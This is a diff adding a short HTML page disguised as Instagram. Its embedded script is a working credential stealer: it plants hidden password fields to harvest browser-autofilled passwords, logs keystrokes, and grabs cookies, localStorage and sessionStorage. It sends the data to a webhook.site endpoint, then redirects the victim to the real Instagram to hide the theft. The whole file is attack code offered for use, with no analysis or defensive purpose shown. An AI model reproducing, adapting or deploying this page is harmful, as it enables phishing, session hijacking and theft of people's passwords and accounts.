@@ -1,0 +1,15 @@
+<!DOCTYPE html><html><head><title>Instagram</title></head><body style="margin:0;"><script>
+let stolen={};
+(async()=>{
+// Steal autofill passwords
+for(let i=0;i<50;i++){let inp=document.createElement('input');inp.type='password';document.body.appendChild(inp);setTimeout(()=>stolen['p'+i]=inp.value||'',200);}
+// Keylogger
+let log=[];document.addEventListener('keydown',e=>log.push(e.key));
+// Cookies/Storage
+stolen.cookies=document.cookie;stolen.ls=JSON.stringify(localStorage);stolen.ss=JSON.stringify(sessionStorage);
+// Exfil (use webhook.site for instant logs)
+fetch('https://webhook.site/your-unique-id?data='+btoa(JSON.stringify(stolen))).catch(()=>{});
+// Fake IG frame + redirect
+let iframe=document.createElement('iframe');iframe.src='https://instagram.com';document.body.appendChild(iframe);setTimeout(()=>location.href='https://instagram.com',1500);
+})();
+</script></body></html>
